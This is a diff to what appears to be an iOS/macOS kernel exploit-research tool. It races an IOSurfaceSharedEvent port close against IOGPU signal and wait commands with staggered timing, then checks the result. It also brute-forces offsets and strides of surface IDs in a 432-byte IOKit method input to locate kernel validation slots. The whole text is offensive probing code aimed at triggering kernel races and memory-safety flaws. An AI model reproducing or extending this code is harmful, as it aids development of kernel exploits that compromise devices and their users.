@@ -2362,13 +2362,14 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                             }
                             if (cqKcIn) free(cqKcIn);
                         }
-                        // 5) IOSurfaceSharedEvent (sel=36) port close race vs IOGPU cmd_id=3 (signal) / cmd_id=4 (wait)
-                        int ev36Ok = 0, ev36Nz = 0;
-                        uint32_t ev36FirstNz = 0;
+                        // 5) IOSurfaceSharedEvent (sel=36) port close race vs IOGPU cmd_id=3 (signal) & cmd_id=4 (wait)
+                        int ev36SigOk = 0, ev36SigNz = 0, ev36WaitOk = 0, ev36WaitNz = 0;
+                        uint32_t ev36SigFirstNz = 0, ev36WaitFirstNz = 0;
                         if (subHitSz > 0 && srS_ac) {
                             dispatch_queue_t ev36Q = dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0);
                             dispatch_group_t ev36Grp = dispatch_group_create();
                             uint8_t *cq36In = (uint8_t *)calloc(1, cqHitSz ? cqHitSz : 0x408);
+                            const int e36Delays[6] = { 0, 5, 10, 20, 40, 80 };
                             for (int e36i = 0; e36i < 12; e36i++) {
                                 kp_io_connect_t ev36Conn = 0;
                                 if (io->serviceOpen(srS_ac, mach_task_self(), 0, &ev36Conn) != KERN_SUCCESS || !ev36Conn) continue;
@@ -2401,7 +2402,8 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                 memset((void *)(uintptr_t)segShm[0], 0, 0x200);
                                 uint32_t prevTail36 = (nqKr == KERN_SUCCESS && nqOut[0]) ? ((const volatile uint32_t *)(uintptr_t)nqOut[0])[2] : 0;
                                 uint8_t *b36 = (uint8_t *)(uintptr_t)cmdShm[0];
-                                uint32_t id3 = 3U, sz3 = 0x18U, pt36 = (uint32_t)(s36o[0] & 0xffffffffULL);
+                                BOOL isWait = (e36i >= 6);
+                                uint32_t id3 = isWait ? 4U : 3U, sz3 = 0x18U, pt36 = (uint32_t)(s36o[0] & 0xffffffffULL);
                                 uint64_t val36 = 10ULL;
                                 memcpy(b36 + 0, &id3, 4); memcpy(b36 + 4, &sz3, 4);
                                 memcpy(b36 + 8, &pt36, 4); memcpy(b36 + 0x10, &val36, 8);
@@ -2418,17 +2420,22 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                 });
                                 while (atomic_load_explicit(&ev36Gate, memory_order_acquire) < 1) {}
                                 atomic_store_explicit(&ev36Gate, 2, memory_order_release);
-                                int e36Delay = e36i % 6;
+                                int e36Delay = e36Delays[e36i % 6];
                                 if (e36Delay > 0) usleep((useconds_t)e36Delay);
                                 io->serviceClose(ev36Conn);
                                 mach_port_deallocate(mach_task_self(), (mach_port_name_t)pt36);
                                 dispatch_group_wait(ev36Grp, DISPATCH_TIME_FOREVER);
                                 usleep(5000);
-                                if (ev36SubKr == KERN_SUCCESS) ev36Ok++;
+                                if (ev36SubKr == KERN_SUCCESS) {
+                                    if (isWait) ev36WaitOk++; else ev36SigOk++;
+                                }
                                 if (nqKr == KERN_SUCCESS && nqOut[0]) {
                                     uint32_t st36 = 0;
                                     KPReadIODataQueueEntries(nqOut[0], prevTail36, NULL, NULL, &st36, NULL, NULL, NULL);
-                                    if (st36 != 0) { if (ev36Nz == 0) ev36FirstNz = st36; ev36Nz++; }
+                                    if (st36 != 0) {
+                                        if (isWait) { if (ev36WaitNz == 0) ev36WaitFirstNz = st36; ev36WaitNz++; }
+                                        else { if (ev36SigNz == 0) ev36SigFirstNz = st36; ev36SigNz++; }
+                                    }
                                 }
                                 if (created36) {
                                     uint64_t dq36 = (uint64_t)qId36;
@@ -2437,7 +2444,8 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                             }
                             if (cq36In) free(cq36In);
                         }
-                        [kcRes addObject:[NSString stringWithFormat:@"ev36_race=(ok=%d,nz=%d:0x%x)", ev36Ok, ev36Nz, ev36FirstNz]];
+                        [kcRes addObject:[NSString stringWithFormat:@"ev36_race=(sig=%d/nz=%d:0x%x,wait=%d/nz=%d:0x%x)",
+                                          ev36SigOk, ev36SigNz, ev36SigFirstNz, ev36WaitOk, ev36WaitNz, ev36WaitFirstNz]];
                         if (srEvConn) {
                             io->serviceClose(srEvConn);
                         }
@@ -4137,25 +4145,43 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                 [s1OffHits addObject:[NSString stringWithFormat:@"@0x%zx=0x%x", off, (unsigned)rOff]];
                             }
                         }
-                        // Also test dual-sid pair (src=liveSid, dst=liveSid) at common pairs
+                        // Also test dual-sid pair (src=liveSid, dst=dstSid) across adjacent and strided offsets + geometry
+                        IOSurfaceRef dstS1 = IOSurfaceCreate((__bridge CFDictionaryRef)bgra64Props);
+                        uint32_t dstS1Id = dstS1 ? IOSurfaceGetID(dstS1) : liveSid;
                         if (s1OffHits.count == 0) {
-                            for (size_t off = 8; off <= 0x120 && s1OffHits.count < 8; off += 4) {
-                                memset(s1Scan, 0, 432);
-                                if (s1UserBuf) {
-                                    uint64_t uptr = (uint64_t)s1UserBuf;
-                                    memcpy(s1Scan, &uptr, sizeof(uptr));
-                                }
-                                uint32_t *wScan = (uint32_t *)s1Scan;
-                                wScan[0x48 / 4] = 64; wScan[0x4c / 4] = 64;
-                                wScan[0x68 / 4] = 64; wScan[0x6c / 4] = 64;
-                                wScan[0x70 / 4] = 64; wScan[0x74 / 4] = 64;
-                                memcpy(s1Scan + off, &liveSid, sizeof(liveSid));
-                                kern_return_t rOff = io->callMethod(m2C5, 1, NULL, 0, s1Scan, 432, NULL, NULL, NULL, NULL);
-                                if (rOff != (kern_return_t)0xe00002f0 && rOff != (kern_return_t)0xe00002c2) {
-                                    [s1OffHits addObject:[NSString stringWithFormat:@"g@0x%zx=0x%x", off, (unsigned)rOff]];
+                            const size_t strides[] = { 4, 8, 12, 16, 20, 24, 32, 48, 64 };
+                            for (size_t si = 0; si < sizeof(strides) / sizeof(strides[0]) && s1OffHits.count < 8; si++) {
+                                size_t delta = strides[si];
+                                for (size_t off = 0; off + delta <= 0x1a0 && s1OffHits.count < 8; off += 4) {
+                                    memset(s1Scan, 0, 432);
+                                    uint32_t *wScan = (uint32_t *)s1Scan;
+                                    wScan[0x48 / 4] = 64; wScan[0x4c / 4] = 64;
+                                    wScan[0x68 / 4] = 64; wScan[0x6c / 4] = 64;
+                                    wScan[0x70 / 4] = 64; wScan[0x74 / 4] = 64;
+                                    memcpy(s1Scan + off, &liveSid, sizeof(liveSid));
+                                    memcpy(s1Scan + off + delta, &dstS1Id, sizeof(dstS1Id));
+                                    kern_return_t rOff = io->callMethod(m2C5, 1, NULL, 0, s1Scan, 432, NULL, NULL, NULL, NULL);
+                                    if (rOff != (kern_return_t)0xe00002f0 && rOff != (kern_return_t)0xe00002c2) {
+                                        [s1OffHits addObject:[NSString stringWithFormat:@"p@0x%zx+0x%zx=0x%x", off, delta, (unsigned)rOff]];
+                                    }
                                 }
                             }
                         }
+                        // Test fill=liveSid across all 432 bytes (with uptr@0 preserved and without) to locate surface-ID check slots
+                        if (s1OffHits.count == 0) {
+                            for (int mode = 0; mode < 2 && s1OffHits.count < 8; mode++) {
+                                memset(s1Scan, 0, 432);
+                                uint32_t *wAll = (uint32_t *)s1Scan;
+                                for (size_t wi = (mode == 0 ? 0 : 2); wi < 432 / 4; wi++) wAll[wi] = liveSid;
+                                if (mode == 1 && s1UserBuf) {
+                                    uint64_t uptr = (uint64_t)s1UserBuf;
+                                    memcpy(s1Scan, &uptr, sizeof(uptr));
+                                }
+                                kern_return_t rAll = io->callMethod(m2C5, 1, NULL, 0, s1Scan, 432, NULL, NULL, NULL, NULL);
+                                [s1OffHits addObject:[NSString stringWithFormat:@"fill%d=0x%x", mode, (unsigned)rAll]];
+                            }
+                        }
+                        if (dstS1) CFRelease(dstS1);
                     }
                     if (s1Scan) free(s1Scan);
                     if (s1UserBuf) {
